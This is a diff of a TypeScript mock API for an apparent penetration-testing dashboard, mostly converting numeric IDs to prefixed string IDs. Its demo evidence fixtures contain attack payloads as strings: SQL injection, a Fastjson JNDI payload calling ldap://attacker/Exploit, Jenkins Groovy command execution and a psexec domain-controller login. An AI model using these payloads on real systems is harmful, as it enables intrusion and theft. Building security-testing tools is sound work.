@@ -37,6 +37,16 @@ import * as D from "./data";
 
 const delay = (ms = 120) => new Promise((r) => setTimeout(r, ms));
 
+let mockIDSequence = 0;
+function mockNewID(prefix: string): string {
+  mockIDSequence += 1;
+  return `${prefix}${String(mockIDSequence).padStart(15 - prefix.length, "0")}`.slice(0, 15);
+}
+
+function mockSnapshotID(trafficID: string): string {
+  return `snapshot${trafficID.slice(-7)}`;
+}
+
 // Requests mutate a runtime copy, never the exported fixtures. This keeps module
 // initialization deterministic for tests/HMR while preserving state across mock calls.
 const mockInterceptHistory = structuredClone(D.interceptHistory);
@@ -49,7 +59,7 @@ const mockTaskTemplates = structuredClone(D.taskTemplates);
 const mockTaskCategories = structuredClone(D.taskCategories);
 const mockConversations = structuredClone(D.conversations);
 const mockRetests: FindingRetest[] = [];
-const mockRetestMessages: Record<number, Activity[]> = {};
+const mockRetestMessages: Record<string, Activity[]> = {};
 
 // ── Finding traffic evidence ──────────────────────────────────────────────────
 // The backend stores request/response snapshots in the evidence table; the detail page
@@ -67,53 +77,62 @@ interface MockBindingSeed {
 // Pre-seeded traffic evidence per finding (finding id → bound capture). Requests are chosen
 // to match the finding's semantics so the demo detail page's "linked traffic" section looks real.
 const mockFindingTrafficSeeds: Record<string, MockBindingSeed[]> = {
-  "f-1": [
+  finding00000001: [
     {
-      traffic_id: "x-2",
+      traffic_id: "traffic00000002",
       role: "proof",
       note: "Injection payload in the q parameter; the response echoes an MSSQL error.",
     },
   ],
-  "f-2": [
-    { traffic_id: "x-8", role: "baseline", note: "Own order id=1001, as the normal baseline." },
-    { traffic_id: "x-9", role: "proof", note: "Changed id to 1002 and read another user's order (IDOR)." },
+  finding00000002: [
+    { traffic_id: "traffic00000008", role: "baseline", note: "Own order id=1001, as the normal baseline." },
+    { traffic_id: "traffic00000009", role: "proof", note: "Changed id to 1002 and read another user's order (IDOR)." },
   ],
-  "f-12": [
-    { traffic_id: "x-15", role: "proof", note: "Fastjson @type JNDI payload; triggers a callback." },
-    { traffic_id: "x-16", role: "verification", note: "Second request confirming the command execution landed." },
+  finding00000012: [
+    { traffic_id: "traffic00000015", role: "proof", note: "Fastjson @type JNDI payload; triggers a callback." },
+    {
+      traffic_id: "traffic00000016",
+      role: "verification",
+      note: "Second request confirming the command execution landed.",
+    },
   ],
-  "f-15": [
-    { traffic_id: "x-17", role: "baseline", note: "Jenkins Script Console reachable unauthenticated." },
-    { traffic_id: "x-18", role: "proof", note: "scriptText runs a Groovy command and returns SYSTEM." },
+  finding00000015: [
+    { traffic_id: "traffic00000017", role: "baseline", note: "Jenkins Script Console reachable unauthenticated." },
+    { traffic_id: "traffic00000018", role: "proof", note: "scriptText runs a Groovy command and returns SYSTEM." },
   ],
-  "f-17": [{ traffic_id: "x-19", role: "proof", note: "psexec logs into the domain controller DC01 as svc_deploy." }],
+  finding00000017: [
+    {
+      traffic_id: "traffic00000019",
+      role: "proof",
+      note: "psexec logs into the domain controller DC01 as svc_deploy.",
+    },
+  ],
 };
 
 // Fixed message bodies for the demo so the detail page's Request/Response are not blank.
 const mockEvidenceBodies: Record<string, { req: string; resp: string }> = {
-  "x-2": {
+  traffic00000002: {
     req: "q=1' AND 1=CONVERT(int,@@version)--",
     resp: '{"error":"Conversion failed when converting the nvarchar value \'Microsoft SQL Server 2019 ...\' to data type int."}',
   },
-  "x-8": { req: "", resp: '{"order_id":1001,"user_id":42,"amount":199.00}' },
-  "x-9": {
+  traffic00000008: { req: "", resp: '{"order_id":1001,"user_id":42,"amount":199.00}' },
+  traffic00000009: {
     req: "",
     resp: '{"order_id":1002,"user_id":77,"amount":1299.00,"address":"Chaoyang District, Beijing ****","phone":"138****6021"}',
   },
-  "x-15": {
+  traffic00000015: {
     req: '{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}',
     resp: '{"status":"error","message":"internal server error"}',
   },
-  "x-16": { req: '{"cmd":"id"}', resp: '{"status":"ok","out":"uid=33(www-data) gid=33(www-data)"}' },
-  "x-17": { req: "", resp: "<html><title>Jenkins Script Console</title>..." },
-  "x-18": { req: "script=println 'whoami'.execute().text", resp: "nt authority\\system" },
-  "x-19": { req: "[psexec] acme/svc_deploy@10.10.10.10", resp: "[*] Got SYSTEM on DC01" },
+  traffic00000016: { req: '{"cmd":"id"}', resp: '{"status":"ok","out":"uid=33(www-data) gid=33(www-data)"}' },
+  traffic00000017: { req: "", resp: "<html><title>Jenkins Script Console</title>..." },
+  traffic00000018: { req: "script=println 'whoami'.execute().text", resp: "nt authority\\system" },
+  traffic00000019: { req: "[psexec] acme/svc_deploy@10.10.10.10", resp: "[*] Got SYSTEM on DC01" },
 };
 
 // Runtime state: finding id → binding list (add/edit/remove/reorder; in-memory demo). Initialized from seeds on first access.
 const mockFindingTraffic: Record<string, FindingTrafficBinding[]> = {};
 const mockFindingTrafficVersion: Record<string, number> = {};
-let mockBindingSeq = 900;
 
 function mockBuildSnapshot(trafficId: string): TrafficEvidenceSnapshot {
   const exchange = mockExchangeById.get(trafficId);
@@ -126,7 +145,7 @@ function mockBuildSnapshot(trafficId: string): TrafficEvidenceSnapshot {
   }
   const body = mockEvidenceBodies[trafficId];
   return {
-    id: `snap-${trafficId}`,
+    id: mockSnapshotID(trafficId),
     source_traffic_id: trafficId,
     captured_at: capturedAt,
     url: exchange?.url ?? "",
@@ -146,9 +165,9 @@ function mockTrafficBindings(findingID: string): FindingTrafficBinding[] {
   if (!mockFindingTraffic[findingID]) {
     const seeds = mockFindingTrafficSeeds[findingID] ?? [];
     mockFindingTraffic[findingID] = seeds.map((seed, index) => ({
-      id: String(++mockBindingSeq),
+      id: mockNewID("binding"),
       finding_id: findingID,
-      snapshot_id: `snap-${seed.traffic_id}`,
+      snapshot_id: mockSnapshotID(seed.traffic_id),
       role: seed.role,
       note: seed.note ?? "",
       position: index,
@@ -201,7 +220,7 @@ function advanceMockRetests() {
   }
 }
 
-function stopMockRetest(conversationID: number) {
+function stopMockRetest(conversationID: string) {
   for (const retest of mockRetests) {
     if (retest.conversation_id !== conversationID || !["pending", "running"].includes(retest.status)) continue;
     retest.status = "stopped";
@@ -215,33 +234,24 @@ const mockAssets = structuredClone(D.assets);
 const mockActivity = structuredClone(D.activity);
 type MockTaskArchiveSnapshot = {
   task: Task;
-  numericTaskID: number;
-  assetIDs: number[];
-  assetSources: Array<[number, MockTaskAssetSource]>;
+  taskID: string;
+  assetIDs: string[];
+  assetSources: Array<[string, MockTaskAssetSource]>;
 };
 type MockTaskArchive = TaskArchive & { snapshot: MockTaskArchiveSnapshot };
 const mockTaskArchives: MockTaskArchive[] = [];
-let nextMockTaskArchiveID = 1;
-const mockTaskAssetIDs = new Map(D.tasks.map((task, index) => [task.id, index + 1]));
 const mockTaskScopes = new Map<string, TaskScopeRow[]>();
 type MockTaskAssetSource = Pick<Asset, "task_source" | "task_source_summary" | "task_source_node_id">;
 const mockTaskAssetSources = new Map<string, MockTaskAssetSource>();
-let nextMockTaskAssetID = D.tasks.length + 1;
 let mockActiveTask = D.ACTIVE_TASK;
 
-function mockTaskAssetSourceKey(taskID: string, assetID: number): string {
+function mockTaskAssetSourceKey(taskID: string, assetID: string): string {
   return JSON.stringify([taskID, assetID]);
 }
 
 function publicMockTaskArchive(archive: MockTaskArchive): TaskArchive {
   const { snapshot: _snapshot, ...item } = archive;
   return structuredClone(item);
-}
-
-function mockArchiveTaskID(taskID: string): number {
-  const numeric = Number(taskID);
-  if (Number.isSafeInteger(numeric) && numeric > 0) return numeric;
-  return mockTaskAssetID(taskID) ?? 0;
 }
 
 function mockTaskArchiveBlocker(taskID: string): string | undefined {
@@ -271,7 +281,7 @@ function mockArchiveTask(taskID: string): MockTaskArchive {
   if (!["paused", "done", "failed", "timeout"].includes(task.status) && !task.paused) {
     throw new Error(task.queued ? "A queued task must be paused first" : "A running task must be paused first");
   }
-  const existing = mockTaskArchives.find((item) => item.task_id === mockArchiveTaskID(taskID));
+  const existing = mockTaskArchives.find((item) => item.task_id === taskID);
   if (existing) throw new Error("The task is already in the archive queue");
   const dependent = mockTasks.find(
     (candidate) =>
@@ -286,9 +296,8 @@ function mockArchiveTask(taskID: string): MockTaskArchive {
   if (dependent)
     throw new Error(`Task #${dependent.id} inherits this task directly and is not archived; cannot archive yet`);
 
-  const numericTaskID = mockArchiveTaskID(taskID);
-  const assetIDs = mockAssets.filter((asset) => asset.task_ids.includes(numericTaskID)).map((asset) => asset.id);
-  const assetSources: Array<[number, MockTaskAssetSource]> = [];
+  const assetIDs = mockAssets.filter((asset) => asset.task_ids.includes(taskID)).map((asset) => asset.id);
+  const assetSources: Array<[string, MockTaskAssetSource]> = [];
   for (const assetID of assetIDs) {
     const source = mockTaskAssetSources.get(mockTaskAssetSourceKey(taskID, assetID));
     if (source) assetSources.push([assetID, structuredClone(source)]);
@@ -298,8 +307,8 @@ function mockArchiveTask(taskID: string): MockTaskArchive {
   const tokens = task.tokens ?? { input_tokens: 0, output_tokens: 0, cache_read_tokens: 0, cache_write_tokens: 0 };
   const now = new Date().toISOString();
   const archive: MockTaskArchive = {
-    id: nextMockTaskArchiveID++,
-    task_id: numericTaskID,
+    id: mockNewID("archive"),
+    task_id: taskID,
     state: "archive_queued",
     phase: "Waiting to archive",
     progress: 0,
@@ -312,7 +321,7 @@ function mockArchiveTask(taskID: string): MockTaskArchive {
     original_status: task.status,
     category_id: task.category_id,
     category_name: task.category_name,
-    source_task_ids: (task.source_task_ids ?? []).map(mockArchiveTaskID).filter((id) => id > 0),
+    source_task_ids: [...(task.source_task_ids ?? [])],
     remaining_timeout_seconds: 0,
     data_counts: {
       assets: assetIDs.length,
@@ -335,7 +344,7 @@ function mockArchiveTask(taskID: string): MockTaskArchive {
     requested_at: now,
     created_at: now,
     updated_at: now,
-    snapshot: { task: structuredClone(task), numericTaskID, assetIDs, assetSources },
+    snapshot: { task: structuredClone(task), taskID, assetIDs, assetSources },
   };
   mockTaskArchives.unshift(archive);
   setTimeout(() => {
@@ -356,7 +365,7 @@ function mockArchiveTask(taskID: string): MockTaskArchive {
     archive.compressed_size = Math.max(1024, Math.round(archive.original_size * 0.32));
     const index = mockTasks.findIndex((item) => item.id === taskID);
     if (index >= 0) mockTasks.splice(index, 1);
-    for (const asset of mockAssets) asset.task_ids = asset.task_ids.filter((id) => id !== numericTaskID);
+    for (const asset of mockAssets) asset.task_ids = asset.task_ids.filter((id) => id !== taskID);
     deleteMockTaskAssetSources(taskID);
     if (mockActiveTask === taskID) {
       mockActiveTask = mockTasks[0]?.id ?? "";
@@ -387,11 +396,10 @@ function mockRestoreArchive(archive: MockTaskArchive): void {
     restored.active = false;
     restored.queued = false;
     if (!mockTasks.some((task) => task.id === restored.id)) mockTasks.push(restored);
-    mockTaskAssetIDs.set(restored.id, archive.snapshot.numericTaskID);
     for (const assetID of archive.snapshot.assetIDs) {
       const asset = mockAssets.find((candidate) => candidate.id === assetID);
-      if (asset && !asset.task_ids.includes(archive.snapshot.numericTaskID)) {
-        asset.task_ids.push(archive.snapshot.numericTaskID);
+      if (asset && !asset.task_ids.includes(restored.id)) {
+        asset.task_ids.push(restored.id);
       }
     }
     for (const [assetID, source] of archive.snapshot.assetSources) setMockTaskAssetSource(restored.id, assetID, source);
@@ -426,7 +434,7 @@ function mockDeleteArchive(archive: MockTaskArchive): void {
   }, 450);
 }
 
-function setMockTaskAssetSource(taskID: string, assetID: number, source: MockTaskAssetSource) {
+function setMockTaskAssetSource(taskID: string, assetID: string, source: MockTaskAssetSource) {
   mockTaskAssetSources.set(mockTaskAssetSourceKey(taskID, assetID), source);
 }
 
@@ -435,27 +443,20 @@ function mockAssetForTask(taskID: string, asset: Asset): Asset {
   return source ? { ...asset, ...source } : asset;
 }
 
-function deleteMockTaskAssetSources(taskID: string, assetID?: number) {
+function deleteMockTaskAssetSources(taskID: string, assetID?: string) {
   if (assetID !== undefined) {
     mockTaskAssetSources.delete(mockTaskAssetSourceKey(taskID, assetID));
     return;
   }
   for (const key of mockTaskAssetSources.keys()) {
-    const [linkedTaskID] = JSON.parse(key) as [string, number];
+    const [linkedTaskID] = JSON.parse(key) as [string, string];
     if (linkedTaskID === taskID) mockTaskAssetSources.delete(key);
   }
 }
 
-function mockTaskAssetID(taskID: string): number | undefined {
-  const numeric = Number(taskID);
-  if (Number.isInteger(numeric) && numeric > 0) return numeric;
-  return mockTaskAssetIDs.get(taskID);
-}
-
 function mockAssetCounts(taskID?: string | null): Record<string, number> {
-  const numericTaskID = taskID ? mockTaskAssetID(taskID) : undefined;
   return mockAssets.reduce<Record<string, number>>((counts, asset) => {
-    if (taskID && (numericTaskID === undefined || !asset.task_ids.includes(numericTaskID))) return counts;
+    if (taskID && !asset.task_ids.includes(taskID)) return counts;
     counts[asset.type] = (counts[asset.type] ?? 0) + 1;
     return counts;
   }, {});
@@ -538,8 +539,8 @@ interface MockAssetTreeNode {
   parent?: string;
   kind: string;
   label: string;
-  asset_id?: number;
-  company_id?: number;
+  asset_id?: string;
+  company_id?: string;
   self: number;
   total: number;
   critical: number;
@@ -551,13 +552,13 @@ interface MockAssetTreeNode {
 
 // mockBuildAssetTree builds the asset tree from a batch of findings (already filtered by other conditions).
 function mockBuildAssetTree(list: (typeof mockFindings)[number][]): MockAssetTreeNode[] {
-  const hit = new Set<number>();
+  const hit = new Set<string>();
   for (const finding of list) {
-    for (const ref of finding.assets ?? []) hit.add(Number(ref.id));
+    for (const ref of finding.assets ?? []) hit.add(ref.id);
   }
 
   // Collect hit assets + fill in ancestors level by level (hosting service / subdomain / IP / root domain).
-  const picked = new Map<number, (typeof mockAssets)[number]>();
+  const picked = new Map<string, (typeof mockAssets)[number]>();
   for (const asset of mockAssets) if (hit.has(asset.id)) picked.set(asset.id, asset);
   for (let round = 0; round < 4; round++) {
     const before = picked.size;
@@ -586,7 +587,7 @@ function mockBuildAssetTree(list: (typeof mockFindings)[number][]): MockAssetTre
 
   const nodes = new Map<string, MockAssetTreeNode>();
   const parentOf = new Map<string, string>();
-  const key = (id: number) => `a:${id}`;
+  const key = (id: string) => `a:${id}`;
   for (const asset of picked.values()) {
     nodes.set(key(asset.id), {
       key: key(asset.id),
@@ -732,7 +733,7 @@ function mockAssetScopeIds(
   while (queue.length > 0) {
     const cur = queue.shift() as string;
     const node = nodes.find((candidate) => candidate.key === cur);
-    if (node?.asset_id) ids.add(String(node.asset_id));
+    if (node?.asset_id) ids.add(node.asset_id);
     for (const child of children.get(cur) ?? []) {
       if (seen.has(child.key)) continue;
       seen.add(child.key);
@@ -768,13 +769,11 @@ function mockTaskCategorySnapshot(): TaskCategory[] {
 }
 
 function mockScopeRows(
-  companyID: number,
+  companyID: string,
   input: unknown,
   existing: ScopeRow[] = [],
 ): { rows: ScopeRow[]; invalid: number; skipped: number } {
   if (!Array.isArray(input)) return { rows: [], invalid: 0, skipped: 0 };
-  let nextID =
-    mockCompanies.flatMap((company) => company.scope ?? []).reduce((max, row) => Math.max(max, row.id), 0) + 1;
   const rows: ScopeRow[] = [];
   let invalid = 0;
   let skipped = 0;
@@ -796,7 +795,7 @@ function mockScopeRows(
       continue;
     }
     const normalized = normalizeCompanyScopeValue(rule);
-    const row: ScopeRow = { id: nextID++, company_id: companyID, kind: rule.kind, raw: rule.value.trim() };
+    const row: ScopeRow = { id: mockNewID("scope"), company_id: companyID, kind: rule.kind, raw: rule.value.trim() };
     if (rule.kind === "domain") row.domain = normalized;
     else if (rule.kind === "ip") row.net = `${normalized}/${normalized.includes(":") ? 128 : 32}`;
     else if (rule.kind === "cidr") row.net = normalized;
@@ -812,13 +811,13 @@ function mockScopeRows(
   return { rows, invalid, skipped };
 }
 
-function mockProfileResolution(profileID: number | undefined, source: TaskLLMResolution["source"]): TaskLLMResolution {
-  const profile = D.llmProfiles.find((item) => Number(item.id) === profileID);
+function mockProfileResolution(profileID: string | undefined, source: TaskLLMResolution["source"]): TaskLLMResolution {
+  const profile = D.llmProfiles.find((item) => item.id === profileID);
   if (!profile) {
     return { name: "", format: "", model: "", source, available: false, reason: "LLM profile does not exist" };
   }
   return {
-    profile_id: Number(profile.id),
+    profile_id: profile.id,
     name: profile.name,
     format: profile.format,
     model: profile.model,
@@ -850,7 +849,7 @@ function mockRoleResolution(task: Task, agentKey: "mainagent" | "planner" | "wor
     return mockProfileResolution(task.active_llm_profile_id, "task_chain");
   }
   const globalProfile = D.llmProfiles.find((item) => item.is_default);
-  if (globalProfile) return mockProfileResolution(Number(globalProfile.id), "global_profile");
+  if (globalProfile) return mockProfileResolution(globalProfile.id, "global_profile");
   return {
     name: "Global profile",
     format: D.llmConfig.provider,
@@ -981,7 +980,7 @@ function sortMockConversations() {
     if (aPinned !== bPinned) return bPinned - aPinned;
     const aTime = a.pinned_at ?? a.updated_at;
     const bTime = b.pinned_at ?? b.updated_at;
-    return bTime.localeCompare(aTime) || b.id - a.id;
+    return bTime.localeCompare(aTime) || b.id.localeCompare(a.id);
   });
 }
 
@@ -1029,9 +1028,9 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const kind = q.get("kind") ?? "";
     const query = (q.get("q") ?? "").trim().toLowerCase();
     const candidates = [
-      ...D.findings.map((finding, index) => ({
+      ...D.findings.map((finding) => ({
         kind: "finding",
-        id: index + 1,
+        id: finding.id,
         label: finding.name || finding.vulnclass,
         description: `${finding.severity} · ${finding.summary}`,
       })),
@@ -1062,7 +1061,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       .sort(
         (a, b) =>
           Number(String(b.id) === query) - Number(String(a.id) === query) ||
-          b.id - a.id ||
+          b.id.localeCompare(a.id) ||
           a.kind.localeCompare(b.kind),
       );
     const offset = Math.max(0, Number(q.get("cursor")) || 0);
@@ -1101,24 +1100,24 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     };
   }
   if (seg[0] === "task-archives" && seg.length === 2 && m === "GET") {
-    const archive = mockTaskArchives.find((item) => item.id === Number(seg[1]));
+    const archive = mockTaskArchives.find((item) => item.id === seg[1]);
     if (!archive) throw new Error("Archive not found");
     return publicMockTaskArchive(archive);
   }
   if (seg[0] === "task-archives" && seg[2] === "restore" && seg.length === 3 && m === "POST") {
-    const archive = mockTaskArchives.find((item) => item.id === Number(seg[1]));
+    const archive = mockTaskArchives.find((item) => item.id === seg[1]);
     if (!archive) throw new Error("Archive not found");
     mockRestoreArchive(archive);
     return publicMockTaskArchive(archive);
   }
   if (seg[0] === "task-archives" && seg.length === 2 && m === "DELETE") {
-    const archive = mockTaskArchives.find((item) => item.id === Number(seg[1]));
+    const archive = mockTaskArchives.find((item) => item.id === seg[1]);
     if (!archive) throw new Error("Archive not found");
     mockDeleteArchive(archive);
     return publicMockTaskArchive(archive);
   }
   if (path === "/task-archives/restore/batch" && m === "POST") {
-    const ids = bodyIDs(b.archive_ids).map(Number);
+    const ids = bodyIDs(b.archive_ids);
     const items = ids.map<ArchiveBatchItem>((id) => {
       const archive = mockTaskArchives.find((item) => item.id === id);
       if (!archive) return { id: String(id), archive_id: id, ok: false, queued: false, error: "Archive not found" };
@@ -1132,7 +1131,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return { items };
   }
   if (path === "/task-archives/delete/batch" && m === "POST") {
-    const ids = bodyIDs(b.archive_ids).map(Number);
+    const ids = bodyIDs(b.archive_ids);
     const items = ids.map<ArchiveBatchItem>((id) => {
       const archive = mockTaskArchives.find((item) => item.id === id);
       if (!archive) return { id: String(id), archive_id: id, ok: false, queued: false, error: "Archive not found" };
@@ -1184,17 +1183,15 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return { tasks: mockTasks.map(publicMockTask), active: mockActiveTask };
   }
   if (path === "/tasks" && m === "POST") {
-    let suffix = 1;
-    while (mockTasks.some((item) => item.id === `t-new-${suffix}`)) suffix++;
-    const id = `t-new-${suffix}`;
+    const id = mockNewID("task");
     const now = new Date();
-    const profileIDs = [...((b.llm_profile_ids as number[] | undefined) ?? [])];
+    const profileIDs = [...((b.llm_profile_ids as string[] | undefined) ?? [])];
     const sourceTaskIDs = [...((b.source_task_ids as string[] | undefined) ?? [])];
-    const companyIDs = [...new Set((b.company_ids as number[] | undefined) ?? [])];
+    const companyIDs = [...new Set((b.company_ids as string[] | undefined) ?? [])];
     if (companyIDs.some((companyID) => !mockCompanies.some((company) => company.id === companyID))) {
       throw new Error("Linked company does not exist or is invalid");
     }
-    const categoryID = typeof b.category_id === "number" ? b.category_id : undefined;
+    const categoryID = typeof b.category_id === "string" ? b.category_id : undefined;
     const category = categoryID === undefined ? undefined : mockTaskCategories.find((item) => item.id === categoryID);
     if (categoryID !== undefined && !category) throw new Error("Task category not found");
     const created: Task = {
@@ -1223,12 +1220,10 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       source_task_ids: sourceTaskIDs,
       company_ids: companyIDs,
     };
-    const numericTaskID = nextMockTaskAssetID++;
-    mockTaskAssetIDs.set(id, numericTaskID);
     const selectedCompanies = new Set(companyIDs);
     for (const asset of mockAssets) {
       if (asset.company_id === undefined || !selectedCompanies.has(asset.company_id)) continue;
-      if (!asset.task_ids.includes(numericTaskID)) asset.task_ids.push(numericTaskID);
+      if (!asset.task_ids.includes(id)) asset.task_ids.push(id);
       const company = mockCompanies.find((candidate) => candidate.id === asset.company_id);
       setMockTaskAssetSource(id, asset.id, {
         task_source: "company",
@@ -1250,7 +1245,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     }
     const now = new Date().toISOString();
     const category: TaskCategory = {
-      id: mockTaskCategories.reduce((maximum, item) => Math.max(maximum, item.id), 0) + 1,
+      id: mockNewID("categor"),
       name,
       task_count: 0,
       created_at: now,
@@ -1260,7 +1255,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return category;
   }
   if (seg[0] === "task-categories" && seg.length === 2 && m === "PATCH") {
-    const category = mockTaskCategories.find((item) => item.id === Number(seg[1]));
+    const category = mockTaskCategories.find((item) => item.id === seg[1]);
     if (!category) throw new Error("Task category not found");
     const name = normalizedTemplateName(b.name);
     if (!name) throw new Error("Category name must not be empty");
@@ -1275,7 +1270,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return { ...category, task_count: mockTasks.filter((task) => task.category_id === category.id).length };
   }
   if (seg[0] === "task-categories" && seg.length === 2 && m === "DELETE") {
-    const categoryID = Number(seg[1]);
+    const categoryID = seg[1];
     const index = mockTaskCategories.findIndex((item) => item.id === categoryID);
     if (index < 0) throw new Error("Task category not found");
     mockTaskCategories.splice(index, 1);
@@ -1290,7 +1285,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const requested = Array.isArray(b.task_ids) ? b.task_ids.map(String) : [];
     const taskIDs = [...new Set(requested)];
     if (taskIDs.length === 0 || taskIDs.length > 100) throw new Error("task_ids count must be 1-100");
-    const categoryID = typeof b.category_id === "number" ? b.category_id : undefined;
+    const categoryID = typeof b.category_id === "string" ? b.category_id : undefined;
     const category = categoryID === undefined ? undefined : mockTaskCategories.find((item) => item.id === categoryID);
     if (categoryID !== undefined && !category) throw new Error("Task category not found");
     const items = taskIDs.map((id) => {
@@ -1308,7 +1303,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (seg[0] === "tasks" && seg[2] === "category" && seg.length === 3 && m === "PATCH") {
     const task = mockTasks.find((item) => item.id === seg[1]);
     if (!task) throw new Error("Task not found");
-    const categoryID = typeof b.category_id === "number" ? b.category_id : undefined;
+    const categoryID = typeof b.category_id === "string" ? b.category_id : undefined;
     const category = categoryID === undefined ? undefined : mockTaskCategories.find((item) => item.id === categoryID);
     if (categoryID !== undefined && !category) throw new Error("Task category not found");
     task.category_id = category?.id;
@@ -1327,7 +1322,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     ) {
       throw new Error("Template name already exists");
     }
-    const nextID = mockTaskTemplates.reduce((max, template) => Math.max(max, template.id), 0) + 1;
+    const nextID = mockNewID("templat");
     const created: TaskTemplate = {
       id: nextID,
       name,
@@ -1340,7 +1335,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return created;
   }
   if (seg[0] === "task-templates" && seg.length === 2 && m === "PATCH") {
-    const template = mockTaskTemplates.find((item) => item.id === Number(seg[1]));
+    const template = mockTaskTemplates.find((item) => item.id === seg[1]);
     if (!template) return {};
     const name = typeof b.name === "string" ? normalizedTemplateName(b.name) : template.name;
     const description = typeof b.description === "string" ? b.description.trim() : template.description;
@@ -1357,11 +1352,11 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     template.description = description;
     template.goal = goal;
     template.updated_at = new Date().toISOString();
-    mockTaskTemplates.sort((a, b) => b.updated_at.localeCompare(a.updated_at) || b.id - a.id);
+    mockTaskTemplates.sort((a, b) => b.updated_at.localeCompare(a.updated_at) || b.id.localeCompare(a.id));
     return template;
   }
   if (seg[0] === "task-templates" && seg.length === 2 && m === "DELETE") {
-    const id = Number(seg[1]);
+    const id = seg[1];
     const index = mockTaskTemplates.findIndex((item) => item.id === id);
     if (index >= 0) mockTaskTemplates.splice(index, 1);
     return { deleted: id };
@@ -1384,14 +1379,10 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "tasks" && seg.length === 2 && m === "DELETE") {
     const id = seg[1];
-    const numericTaskID = mockTaskAssetID(id);
     const index = mockTasks.findIndex((item) => item.id === id);
     if (index >= 0) mockTasks.splice(index, 1);
-    mockTaskAssetIDs.delete(id);
     deleteMockTaskAssetSources(id);
-    if (numericTaskID !== undefined) {
-      for (const asset of mockAssets) asset.task_ids = asset.task_ids.filter((taskID) => taskID !== numericTaskID);
-    }
+    for (const asset of mockAssets) asset.task_ids = asset.task_ids.filter((taskID) => taskID !== id);
 
     let findingsDeleted = 0;
     if (b.delete_findings) {
@@ -1435,8 +1426,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     };
   }
   if (seg[0] === "tasks" && seg[2] === "llm" && m === "PUT") {
-    const ids = [...((b.llm_profile_ids as number[] | undefined) ?? [])];
-    const activeID = typeof b.active_llm_profile_id === "number" ? b.active_llm_profile_id : ids[0];
+    const ids = [...((b.llm_profile_ids as string[] | undefined) ?? [])];
+    const activeID = typeof b.active_llm_profile_id === "string" ? b.active_llm_profile_id : ids[0];
     const target = mockTasks.find((item) => item.id === seg[1]);
     if (target) {
       target.llm_profile_ids = ids;
@@ -1478,12 +1469,11 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       ) {
         throw new Error("Worker state has changed");
       }
-      const numId = Number(id.replace(/\D/g, "")) || 0;
       if (b.mode === "hard") {
         // hard delete: remove from the list and return cascade-delete counts.
         mockIntents.splice(index, 1);
         return {
-          id: numId,
+          id,
           state: "",
           deleted: {
             intents: 1,
@@ -1496,19 +1486,19 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       // soft delete (default): mark deleted + record the reason, keeping the node.
       intent.state = "deleted";
       intent.delete_reason = String(b.reason ?? "");
-      return { id: numId, state: "deleted" };
+      return { id, state: "deleted" };
     }
     const action = b.action === "resume" ? "resume" : "pause";
     const result = controlMockIntent(id, action);
     if (!result.ok) throw new Error(result.error ?? "Worker state has changed");
-    return { id: Number(id.replace(/\D/g, "")) || 0, state: result.state };
+    return { id, state: result.state };
   }
   if (seg[0] === "tasks" && seg[2] === "intents" && seg[4] === "messages" && m === "POST") {
     const id = seg[3];
     const result = sendMockWorkerMessage(id, String(b.message ?? ""), String(b.request_id ?? ""));
     if (!result.ok) throw new Error(result.error ?? "Worker state has changed");
     return {
-      id: Number(id.replace(/\D/g, "")) || 0,
+      id,
       state: result.state ?? "running",
       accepted: true,
       request_id: result.requestId ?? "",
@@ -1535,7 +1525,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   // ── Coverage / coverage graph / asset links (per task) ──
   if (seg[0] === "tasks" && seg[2] === "coverage" && seg.length === 3) return D.coverage;
   if (seg[0] === "tasks" && seg[2] === "coverage-graph") return D.coverageGraph;
-  if (seg[0] === "tasks" && seg[2] === "asset-refs") return D.assetRefsFor(Number(q.get("asset_id") ?? 0));
+  if (seg[0] === "tasks" && seg[2] === "asset-refs") return D.assetRefsFor(q.get("asset_id") ?? "");
 
   // ── Task test scope (add/remove/list) ──
   if (seg[0] === "tasks" && seg[2] === "scope" && seg.length === 3 && m === "GET") {
@@ -1546,8 +1536,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const kind = String(b.kind ?? "") as TaskScopeRow["kind"];
     const value = String(b.value ?? "").trim();
     const row: TaskScopeRow = {
-      id: Date.now(),
-      task_id: mockTaskAssetID(seg[1]) ?? Number(seg[1]),
+      id: mockNewID("scope"),
+      task_id: seg[1],
       kind,
       source: "manual",
     };
@@ -1558,7 +1548,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return row;
   }
   if (seg[0] === "tasks" && seg[2] === "scope" && seg.length === 4 && m === "DELETE") {
-    const id = Number(seg[3]);
+    const id = seg[3];
     mockTaskScopes.set(
       seg[1],
       (mockTaskScopes.get(seg[1]) ?? []).filter((row) => row.id !== id),
@@ -1642,11 +1632,10 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/assets" && m === "GET") {
     const type = q.get("type") ?? "";
     const taskID = q.get("task_id");
-    const numericTaskID = taskID ? mockTaskAssetID(taskID) : undefined;
     const dsl = q.get("dsl") ?? "";
     const list = mockAssets.filter((asset) => {
       if (type && asset.type !== type) return false;
